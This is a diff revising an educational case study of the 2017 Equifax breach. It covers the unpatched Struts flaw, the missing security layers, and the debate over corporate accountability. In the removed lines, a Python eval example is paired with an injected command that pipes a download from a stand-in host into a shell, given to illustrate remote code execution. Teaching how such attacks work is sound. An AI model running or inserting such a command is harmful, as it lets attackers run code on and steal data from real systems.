@@ -1,147 +1,166 @@
 ---
 title: "The Equifax Breach"
-subtitle: "How 147 million people were harmed by a company none of them chose — a COMP 1150 case study"
+subtitle: "How 147 million people were harmed by a company most of them never chose"
 author: "Brendan Shea, PhD"
 date: last-modified
-bibliography: refs.bib
 ---
 
 ::: {.case-at-a-glance}
-- **Who:** Equifax, one of three companies that quietly hold financial dossiers on nearly every adult in America; Richard Smith, its CEO; the security staff who circulated a patch warning that never reached the right servers; and 147 million people who never agreed to any of it.
-- **What:** In 2017, attackers walked through a single unpatched hole in a public website and, over eleven unwatched weeks, copied the Social Security numbers, birth dates, and addresses of nearly half the U.S. population. Almost every safeguard that should have stopped them was missing, expired, or misconfigured.
-- **Where / When:** Equifax's consumer-dispute portal, breached mid-May 2017; discovered July 29; disclosed September 7. Attributed by the U.S. Department of Justice, in 2020, to four members of the Chinese military.
-- **Why it matters:** The victims were not Equifax's customers. They were its product — data collected without consent, held without permission, and impossible to take back. This case is about the collision between [breach inevitability]{.key-term} — the grim truth that any defender can be beaten — and [accountability]{.key-term}, the question of who answers when the people harmed never had a choice.
-- **Concepts at play:** known vulnerabilities and patching, remote code execution as [untrusted input becoming code]{.key-term}, certificates and monitoring, credential storage, [defense in depth]{.key-term}, data as a liability
+- **Who:** Equifax, a company that keeps credit records on almost every adult in the United States; the attackers who broke in; and about 147 million people whose data they took.
+- **What:** Attackers used a known software flaw that Equifax had not fixed. They copied names, birth dates, and Social Security numbers for 76 days before anyone stopped them.
+- **Where / When:** An Equifax website, May to July 2017. The public learned about it on September 7, 2017.
+- **Why it matters:** Any company can be attacked. But the people who were harmed did not choose Equifax, and most could not leave it. What did the company owe them?
+- **Concepts at play:** [vulnerabilities]{.key-term} and [patches]{.key-term}, input that becomes a command, certificates, network segments, and [defense in depth]{.key-term}
 :::
 
 ## The Case
 
-On March 7, 2017, the Apache Software Foundation published an urgent fix. A flaw in Struts — free software that thousands of companies use to build websites — let an attacker send a specially crafted web request and make the server *run commands*. Not read data. Run commands. The flaw got a name, CVE-2017-5638, and a severity score near the maximum. The message to everyone using Struts was blunt: patch now.
+Have you ever asked for a credit card, a car loan, or an apartment? If so, someone probably checked your credit report. Three large companies collect most of these reports in the United States. Equifax is one of them. Banks and stores send it information about you, and it sells reports about you to others. You do not sign up for this.
 
-Equifax used Struts. Its own security team saw the alert and did the right thing — it sent a company-wide email telling the responsible teams to apply the patch. But the email went to a distribution list that did not include the people running a system called ACIS, the online portal where consumers dispute errors on their credit reports. A follow-up scan, meant to catch any server that had missed the patch, was pointed at the wrong directory and found nothing. And so, on one public-facing website, the hole stayed open.
-
-::: {.context-box}
-**A known vulnerability, and the patch gap.** A [vulnerability]{.key-term} is a weakness an attacker can exploit. When researchers find one in widely used software, it is published with an ID (a "CVE") and, usually, a patch. That publication is a double-edged sword: defenders learn to fix it, but attackers learn exactly what to look for. The dangerous window is the gap between "patch available" and "patch applied" — and applying patches across thousands of servers is unglamorous, endless work that is easy to get slightly wrong. Equifax's gap was about two months. Attackers need only one.
-:::
-
-In the middle of May, they came through it. Once inside that single web server, the attackers found they could go almost anywhere. The network was not divided into sealed compartments, so one foothold opened onto dozens of systems. They discovered files containing usernames and passwords stored in plain, readable text — the keys to 51 different databases, left lying in the open. And then they began, patiently, to take what those databases held.
-
-For seventy-six days, nobody noticed.
-
-They should have. Equifax ran a device designed to inspect traffic leaving the network and flag anything suspicious — exactly the kind of monitoring that catches a slow leak. But to inspect encrypted traffic, that device needed a valid security certificate, and its certificate had expired *nineteen months earlier*. For over a year and a half, the guard at the exit had been standing with its eyes closed. The attackers pulled data out in small, unremarkable chunks, week after week, and the alarm that should have screamed stayed silent.
+On March 7, 2017, the group behind a free program called Apache Struts announced a dangerous flaw. Many companies used Struts to build their websites. The flaw let an attacker send a specially made web request and run commands on the company's server. A fix was ready. The advice was simple: install it now.
 
 ::: {.context-box}
-**Defense in depth, and why the first mistake isn't the whole story.** No serious security rests on a single wall. [Defense in depth]{.key-term} means stacking independent safeguards, so that when one fails — and one always eventually fails — another is waiting: divide the network so a single breach can't reach everything; store credentials as unreadable hashes, never plain text; watch the exits for data leaving. Equifax's break-in was one failure. Its *catastrophe* was that behind that failure stood no second layer, no third, no fourth. The depth of the collapse, not the first open door, is what turned a break-in into a national event.
+**Vulnerabilities and patches.** A [vulnerability]{.key-term} is a weakness that an attacker can use. A [patch]{.key-term} is a software update that fixes it. When a patch comes out, everyone learns about the weakness, including attackers. So a race begins. Can you install the patch before someone uses the flaw against you?
 :::
 
-On July 29, a technician finally renewed the expired certificate. The monitoring device blinked awake — and instantly lit up with eleven weeks of theft, already complete. The data of 147 million people was gone: names, Social Security numbers, birth dates, addresses, some driver's license numbers, and the credit card numbers of hundreds of thousands.
+Equifax's security team saw the warning. On March 9, it emailed more than 400 people. Company rules said that a serious flaw must be fixed within 48 hours.
 
-What followed made the wound worse. In the weeks between the internal discovery and the public announcement, three Equifax executives sold company stock; one, Jun Ying, was later convicted of insider trading. When Equifax finally told the public on September 7, it directed worried people to a hastily built website — one that looked so much like a scam that security tools flagged it, and Equifax's own official Twitter account, confused, sent users to a lookalike site a researcher had set up to prove the point. The company offered free credit monitoring, provided by Equifax itself, initially wrapped in fine print requiring customers to give up their right to sue.
+One system was missed. It was an old website, first built in the 1970s and changed many times since, where people could report mistakes in their credit reports. The security team also ran scans to look for the flaw. The scans did not find it. One of them had looked in the main folder but not in the folder where Struts was kept.
 
-CEO Richard Smith retired and was called before Congress. In 2019, Equifax agreed to a settlement worth up to roughly $700 million. In 2020, the Justice Department indicted four members of the Chinese People's Liberation Army for the intrusion.
+On May 13, attackers came in through that website. The flaw had been public for about two months.
 
-And then the story simply... ended. The stock recovered. The company grew. The people whose most sensitive numbers now circulate forever received, most of them, a few dollars or an offer of monitoring. The interesting question was never *how* the breach happened — the autopsy is thorough and damning. It is *who was supposed to pay for it, and why almost no one did.*
+The website needed to use three databases. But nothing closed it off from the rest of the network. The attackers found a file of usernames and passwords that was not encrypted, and those passwords opened 48 more databases. They searched about 9,000 times. In 265 of those searches, they found personal data that was not encrypted either [@houseoversight2018].
 
-## How It Worked
+Equifax had a device that could have seen the data leaving. To read encrypted traffic, the device needed a valid [certificate]{.key-term}, a kind of digital ID card that has an end date. The certificate had expired. By the House committee's count, it had been expired for 19 months. During that time, the device let traffic pass without reading it.
 
-The break-in and the catastrophe are two different technical stories. The first is about a single class of bug. The second is about everything that wasn't there to catch it.
+On July 29, someone finally installed a new certificate. Staff noticed strange traffic almost at once. The next day, Equifax took the website offline. The attackers had been inside for 76 days.
 
-### The break-in: when input becomes a command
+They had taken names and birth dates for about 147 million people, and Social Security numbers for 145.5 million. They also got about 209,000 payment card numbers [@ftc2019press]. You can cancel a stolen card. You cannot easily change your Social Security number, and you can never change your birth date.
 
-The Struts flaw belongs to the most important family of vulnerabilities in this whole subject: input that the program treats as *code* instead of *data*. The attacker sends what looks like an ordinary piece of a web request, but the server, instead of just reading it, *executes* it.
+::: {.context-box}
+**Defense in depth.** Good security does not trust one wall. [Defense in depth]{.key-term} means using several layers, so that when one fails, another can still stop the attack. A bank has a locked door, a camera, a guard, and a safe. If a thief opens the door, the money is still in the safe.
+:::
 
-You can see the shape of the bug in a tiny, deliberately foolish "calculator" that runs whatever a user types:
+The next weeks went badly. Equifax told the public on September 7, about six weeks after it found the attack. It set up a new website for worried people. A researcher made a fake copy, with a very similar name, to show how easily people could be fooled. Equifax's own Twitter account then sent people to the fake one.
 
-```python
-def calculate(expression):
-    return eval(expression)   # runs the input as a Python command
+There were also questions about money. Four executives had sold company stock in the first days of August. A committee of Equifax's board looked into it and reported that they had not known about the breach [@cnn2017equifax]. In a separate case, another Equifax executive, Jun Ying, pleaded guilty to insider trading. He had worked out that something was wrong and sold his stock before the public knew. He was sentenced to four months in prison [@doj2019ying].
 
-print(calculate("2 + 2"))       # 4
-print(calculate("100 * 12"))    # 1200
+The chief executive, Richard Smith, retired and went to Congress to explain. He spoke of one person who had failed to pass on the warning. By then, Equifax had fired a senior manager, Graeme Payne, for not forwarding that email. Payne watched the hearing. This is what he later told investigators about it:
+
+> And here we are in front of Congress testifying that, oh, no, it was just a simple act of one person who forgot to forward an email, which is just way, way simple – just a gross simplification.
+>
+> Graeme Payne, former Equifax manager [quoted in @houseoversight2018]
+
+In 2019, Equifax agreed to pay at least $575 million, and up to $700 million, to settle claims by the federal government and the states. In 2020, the United States charged four members of the Chinese military with the attack [@doj2020equifax]. They have not been tried in court.
+
+## How It Worked: One Hole, Four Missing Layers
+
+### How the attackers got in
+
+A website receives text from strangers all day: names, searches, messages. It should treat that text as **information to read**. The Struts flaw let some of the text become **instructions to follow**.
+
+Imagine that you work at a front desk. Your boss says, "Copy down whatever visitors write on this form." A visitor writes, "Open the safe and give me the money." A good worker copies the sentence. A dangerous worker *does* it.
+
+Here is the same mistake as a short program, and then a safer version:
+
+```text
+DANGEROUS                          SAFER
+
+read text from the visitor         read text from the visitor
+run text as a command              IF text is on the list of allowed answers THEN
+                                       use text
+                                   ELSE
+                                       refuse it and show an error
 ```
 
-For a user typing `2 + 2`, this works perfectly — which is exactly why such bugs survive. But `eval` doesn't *check* anything; it runs whatever arrives. Hand it something that isn't arithmetic at all —
+When an attacker can make someone else's computer run commands from far away, it is called [remote code execution]{.key-term}. It is one of the most serious kinds of flaw. The Struts mistake was hidden in a place few people think about: a short label in each web request that says what kind of content is being sent.
 
-```python
-# An attacker doesn't send "2 + 2". They send code:
-#   __import__('os').system('curl evil.example/steal | sh')
-# and the server, treating input as a command, runs it.
-```
+### Why it became a disaster
 
-— and the calculator becomes a way to run the attacker's commands on your machine. That is [remote code execution]{.key-term}, the most dangerous outcome in security, and it is the same root confusion behind every injection attack: **the program let untrusted input cross the line from data into code.** Struts made that mistake while parsing a header almost nobody thinks about. The fix, then and always, is to treat input as inert data and never let it reach a place where it can execute.
+The hole let the attackers through one door. The next table follows them past the layers that should have stopped them.
 
-### The catastrophe: the layers that weren't there
-
-One open door lets an attacker in. It should not let them reach everything, stay for months, and leave with half a country's identities. That it did is a story of missing layers — each one a safeguard that, had it existed, would have shrunk the disaster. Walk the attack past the defenses that should have met it:
-
-| Stage of the attack | What should have stopped it | What Equifax had |
+| What the attackers did | What should have stopped them | What Equifax had |
 |---|---|---|
-| Crafted request hits the portal | the patch, applied within days | a two-month gap; the alert never reached the team |
-| Attacker spreads from one server | network segmentation, sealing compartments | a flat network; one foothold reached dozens of systems |
-| Attacker reads database logins | credentials stored as unreadable hashes | usernames and passwords in plain text |
-| Data streams out for 76 days | monitoring that watches the exits | a monitor blinded by a certificate expired 19 months |
+| Came in through a known flaw | A patch, installed quickly | No patch on this website for more than four months |
+| Moved to other databases | [Network segments]{.key-term}: walls between parts of the network | No wall between this website and 48 other databases |
+| Used stored passwords | Passwords kept encrypted in a protected place | A file of passwords with no encryption |
+| Copied data for 76 days | A device that checks traffic leaving the network | A device that could not read the traffic, because its certificate had expired |
 
-: Each stage of the Equifax attack, the defense that should have stopped it, and what Equifax actually had.
+: Four layers that should have stopped the attack, and what was there.
 
-Read the table top to bottom and a pattern appears: not one failure, but four, stacked — and each was a lesson known to the field for decades. The attacker needed a single hole. Equifax needed all four defenses working, on every system, continuously, for years. That asymmetry is real, and it is the strongest thing that can be said in the company's defense. It is also where the argument begins.
+One failure let the attackers in. The other three turned a break-in into one of the largest thefts of personal data in history.
 
 ## The Argument the Breach Started
 
-The positions connect: each answers the one before.
+### "This could have been prevented"
 
-### The negligence argument: this was preventable
-
-To the congressional investigators who spent a year reconstructing the breach, the conclusion was not close. A patch existed for two months. The scan that should have caught the miss was misconfigured. Credentials sat in plain text. The monitoring certificate had been dead for over a year. Any one of these, fixed, might have stopped or shrunk the theft.
+The House committee that studied the breach was direct. It called the breach "entirely preventable."
 
 ::: {.argument}
-**The Negligence Argument**
+**The Carelessness Argument**
 
-1. Equifax held some of the most sensitive data in the country, which imposes a correspondingly high duty of care.
-2. The failures were not exotic — an unapplied patch, a flat network, plaintext passwords, dead monitoring — and each was a well-known, basic safeguard.
-3. Multiple independent safeguards were absent at once, so this was not one unlucky slip but a systemic collapse of ordinary care.
-4. Therefore the breach was preventable negligence, and Equifax is responsible for the harm it caused.
+1. Equifax held very private data about millions of people, and it was missing several basic safeguards.
+2. A company that holds data like this without basic safeguards has been careless.
+3. With those safeguards, the theft would probably have been stopped, or much smaller.
+4. Therefore, Equifax is responsible for much of the harm.
 :::
 
-The evidence is the autopsy itself [@houseoversight2018]. The weight rests on premise 2 — that these were *basic* measures a competent custodian would have had. That is the premise the reply contests, by arguing that "basic" is a fantasy of hindsight.
+### "Everyone gets attacked"
 
-### The inevitability reply: any defender can be beaten
-
-Security professionals — including many with no love for Equifax — push back on the comfort of the word *preventable*. Defense, they point out, is brutally asymmetric. And the attacker here was not a bored teenager; it was, according to the Justice Department, a unit of a nation's military [@doj2020equifax].
+Many security workers feel some sympathy for the other side. Defending a large network is hard work, and it never ends.
 
 ::: {.argument}
-**The Inevitability Reply**
+**The Hard-Job Reply**
 
-1. An attacker needs to find one weakness; a defender must cover every weakness, on every system, at every moment, forever.
-2. In any large organization, there is *always* some unpatched server, some misconfiguration, some expired certificate — perfect security is not an achievable state.
-3. This attacker was a well-resourced nation-state, against which even elite defenders have fallen.
-4. Therefore "could a mistake be found?" is the wrong test — a mistake can always be found afterward — and calling the breach simple negligence mistakes the ordinary condition of computing for a special failure.
+1. An attacker needs to find only one mistake. A defender must prevent all of them, on every computer, every day.
+2. Every large company has some old system, missed update, or expired certificate.
+3. After an attack, it is always easy to find the mistake and say, "You should have known."
+4. Therefore, finding a mistake does not prove that a company was careless.
 :::
 
-There is real steel here, and every honest engineer feels it. Breaches are not rare accidents; they are a constant background weather, and hindsight makes every one look avoidable. But notice what the reply proves and what it doesn't. It shows that *perfect* security is impossible — which is true, and which no one disputes. It says nothing about whether Equifax exercised *reasonable* care, and nothing at all about the question the next move raises: whoever is to blame for the hole, why did the cost land where it did?
+The reply is right about one thing: perfect security is impossible. The question is whether it fits *this* case. The flaw was public, the patch was free, and the company's own rule was 48 hours. The map below shows the exchange. Notice exactly which claim the objection attacks.
 
-**The accountability objection.** Grant the reply entirely. Say breaches are inevitable. The scandal then is not the hole; it is the *incentive structure* around it. When a store leaks its customers' data, those customers can leave, and the fear of that loss pressures the store to invest in security. Equifax faced no such pressure, because **the people it harmed were never its customers.** You do not choose Equifax. You cannot quit Equifax. It gathers its dossier on you whether you consent or not, and sells it to others. So the market signal that is supposed to punish bad security — customers walking away — cannot reach it, because the victims were never doing business there to begin with. The security writer Bruce Schneier names the deeper problem: data is not an asset but a *toxic asset*, a liability that, when it leaks, poisons other people — much like industrial pollution [@schneier2016]. And pollution is not controlled by hoping factories care. It is controlled by making them liable for the damage downstream. This objection reframes the whole dispute: the negligence argument and the inevitability reply are fighting over blame for the door, while the people who actually paid stand outside the argument entirely, having never been asked.
+![An argument map of the Carelessness Argument. The objection says that every large company has mistakes like these. The reply says that this was a group of failures, and that Equifax broke its own rule. "Answered" only means that someone has replied. It does not say who is right.](diagrams/equifax.svg){#fig-equifax-map .argument-map fig-alt="Main conclusion: Equifax is responsible for much of the harm. Together, Equifax held very private data, and it was missing several basic safeguards and A company that holds data like this without basic safeguards has been careless and With those safeguards, the theft would probably have been stopped or been much smaller support Equifax is responsible for much of the harm. Every large company has some missed update or expired certificate. Finding one does not prove carelessness objects to A company that holds data like this without basic safeguards has been careless. Four layers failed together, and Equifax broke its own 48-hour rule rebuts Every large company has some missed update or expired certificate. Finding one does not prove carelessness. A company that holds data like this without basic safeguards has been careless: answered. Every large company has some missed update or expired certificate. Finding one does not prove carelessness: challenged."}
 
-### Where it rests today: a cost of doing business
+### Who can walk away?
 
-The years since sharpened the objection rather than answering it. Data-breach notification laws spread across the states, so companies must now *tell* you when they lose your data — a real gain in transparency that changes the incentives less than it seems. Settlements grew larger, but for a company Equifax's size, even $700 million reads as a cost of doing business, a bad quarter rather than an existential threat. The tidy lesson — collect less data, since you cannot lose what you never held — is widely praised and almost universally ignored, as every company races to gather more. Equifax itself is now larger than it was in 2017.
+There is a different question behind this one. Suppose a restaurant makes you sick. You stop eating there, and you tell your friends. The restaurant has a strong reason to keep its kitchen clean.
 
-Which leaves the question the case cannot escape. If losing the defining personal data of 147 million people — people who never signed up, never consented, and can never get that data back — costs a company less than a single good quarter, then what, exactly, is the deterrent? And if the answer is *almost none*, then the choice is stark: either we accept that the custodians of our most sensitive information have little reason to protect it, or we decide, as we once decided about factories and rivers, that some harms are too widely shared to be left to the goodwill of those who profit from causing them. Whose job is it to make that choice — and why has no one made it?
+Now think about Equifax. Its main customers are the banks and other businesses that buy reports. You are not the customer. You are what the report is about. If Equifax loses your data, you cannot take your data and leave.
+
+The security writer Bruce Schneier argues that companies think about data in the wrong way. They see it as something valuable, so they keep everything. He uses another picture:
+
+> What all these data breaches are teaching us is that data is a toxic asset and saving it is dangerous.
+>
+> Bruce Schneier, 2016 [@schneier2016]
+
+If data is like a dangerous chemical, then two things follow. A company should store as little as it can. And when it spills, the company should pay for the cleanup.
+
+### Where it rests today
+
+Some things changed. By 2018, every state had a law saying that companies must tell people about a breach. Since 2018, federal law has also let you freeze your credit for free. A [credit freeze]{.key-term} stops most lenders from seeing your report, so a thief cannot easily open an account in your name.
+
+People still disagree about whether Equifax paid enough.
+
+- **Yes, or close to it:** Hundreds of millions of dollars is a real penalty. Several leaders lost their jobs. People who could show losses were able to ask for money, and free help with identity theft continues until January 2029 [@ftc2019equifax].
+- **No:** Most of the people affected received little or no money. Their Social Security numbers may be used against them for the rest of their lives. Equifax is still in business, and it still holds their data.
+
+If you were writing the rules, what would make a company protect the data of people who cannot leave?
 
 ## Discussion Questions
 
-1. The break-in worked because the server treated untrusted input as commands to run, instead of as data to read. Explain that idea in your own words. Then give an everyday example — outside computing — where mixing up "instructions" and "information" could go badly wrong.
-2. State the Negligence Argument and the Inevitability Reply in your own words. Are they disagreeing about the *facts* of what happened, or about the *standard* a company should be held to? Defend your reading.
-3. You are the security lead the week the Struts patch is released. You have a hundred urgent tasks and a patch that probably doesn't affect any critical system. Walk through how you decide what to do — and name the pressures that could lead you into Equifax's mistake.
-4. Pick an industry that handles something hazardous: a bank with money, a chemical plant, an airline. Should a company that holds your personal data be regulated more like that industry? Argue for a position.
-5. You cannot opt out of Equifax, and you were never its customer. Does a company owe a *different* duty to people who chose it than to people who never did? If so, what should that duty be?
+1. The attack worked because a computer treated information as instructions. Explain that idea in your own words. Then give an example from everyday life where mixing up the two could cause trouble.
+2. Put the Carelessness Argument and the Hard-Job Reply in your own words. Do they disagree about what happened, or about how careful a company must be?
+3. You lead the security team on the day the Struts patch comes out. You have a hundred other urgent jobs. What do you do in the first 48 hours? How will you know that nothing was missed?
+4. Graeme Payne was fired for not forwarding an email. Was that fair? What would you want to know before you decide?
+5. Choose another organization that holds data about you, such as a school, a hospital, or a store. Could you leave if it lost your data? Should the law treat it differently from Equifax?
 
 ## Further Reading
 
-- The U.S. House Oversight Committee's investigation — the detailed autopsy of the patch, the certificate, and the credentials [@houseoversight2018].
-- The Government Accountability Office's report on the breach and the federal response [@nist2017equifax].
-- The Department of Justice indictment attributing the intrusion to four members of the Chinese military [@doj2020equifax].
-- Bruce Schneier, "Data Is a Toxic Asset" — the argument that held data is a liability to be minimized, not an asset to be hoarded [@schneier2016].
-- The Federal Trade Commission's summary of the settlement and what affected people were owed [@ftc2019equifax].
+- U.S. House Committee on Oversight and Government Reform, *The Equifax Data Breach* (2018). The most detailed account, and the main source for this case [@houseoversight2018].
+- U.S. Government Accountability Office, *Data Protection* (2018). A shorter government report on the breach [@gao2018equifax].
+- Bruce Schneier, "Data Is a Toxic Asset, So Why Not Throw It Out?" (2016). A short essay on why companies should keep less data [@schneier2016].
+- Federal Trade Commission, "Equifax Data Breach Settlement." What the settlement offered to people whose data was taken [@ftc2019equifax].
 
 ## References
 
